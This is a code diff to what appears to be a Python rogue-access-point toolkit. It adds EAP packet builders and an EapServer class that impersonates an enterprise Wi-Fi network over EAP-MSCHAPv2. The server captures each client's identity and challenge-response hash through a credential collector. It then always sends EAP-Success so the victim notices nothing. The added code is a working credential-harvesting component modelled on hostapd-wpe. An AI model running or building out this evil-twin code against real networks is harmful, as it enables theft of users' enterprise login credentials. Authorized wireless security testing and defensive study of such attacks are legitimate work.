@@ -139,6 +139,16 @@ def build_mschap_response(peer_challenge, nt_response, name, eap_id=1, ms_id=0,
         (4 + len(body)).to_bytes(2, "big") + body
 
 
+def build_eap_success(eap_id):
+    """an EAP-Success packet (the twin accepts, so the client sees nothing wrong)"""
+    return bytes([EAP_SUCCESS, eap_id & 0xff, 0, 4])
+
+
+def build_eap_failure(eap_id):
+    """an EAP-Failure packet"""
+    return bytes([EAP_FAILURE, eap_id & 0xff, 0, 4])
+
+
 # --- the credential collector ---------------------------------------------
 
 class EapCollector:
@@ -185,3 +195,53 @@ class EapCollector:
                "hash": digest, "validated_cert": False}
         self.captures.append(rec)
         return rec
+
+
+# --- the EAP server state machine -----------------------------------------
+
+class EapServer:
+    """the **server** side of the EAP-MSCHAPv2 exchange, as a pure state machine —
+    the clean-room core of what `hostapd-wpe` drives.
+
+    It runs the exchange a rogue enterprise AP would: send Request/Identity,
+    receive the identity, send an MSCHAPv2 Challenge carrying its own
+    AuthenticatorChallenge, receive the client's MSCHAPv2 Response, record the
+    capture (via `EapCollector`) and **accept** it (EAP-Success — the twin never
+    rejects, so a mis-configured client sees nothing wrong). It turns a received
+    EAP frame into the next frame to send plus any capture; the transport (EAPOL
+    over the rogue AP, which the image's missing authenticator still gates) is the
+    module's job. Seeded with the AuthenticatorChallenge: random on a live twin,
+    fixed in tests.
+    """
+
+    def __init__(self, auth_challenge, essid=None, eap_id=0):
+        self.auth_challenge = auth_challenge
+        self.essid = essid
+        self.collector = EapCollector(auth_challenge, essid)
+        self._id = eap_id & 0xff
+        self.state = "start"
+        self.capture = None
+
+    def start(self):
+        """the first frame to send: EAP-Request/Identity"""
+        self._id = (self._id + 1) & 0xff
+        self.state = "identity"
+        return build_eap_identity("", eap_id=self._id, code=EAP_REQUEST)
+
+    def feed(self, eap_bytes):
+        """consume a client EAP frame; return ``(reply_or_None, capture_or_None)``.
+        A Response/Identity gets the MSCHAPv2 Challenge; an MSCHAPv2 Response is
+        recorded and gets EAP-Success."""
+        cap = self.collector.feed(eap_bytes)
+        if cap is not None:
+            self.capture = cap
+            self.state = "done"
+            return build_eap_success(self._id), cap
+        p = parse_eap(eap_bytes)
+        if p and p.get("code") == EAP_RESPONSE and p.get("type") == EAP_IDENTITY:
+            self._id = (self._id + 1) & 0xff
+            self.state = "challenge"
+            return (build_mschap_challenge(self.auth_challenge,
+                                           name=self.essid or "",
+                                           eap_id=self._id), None)
+        return None, None
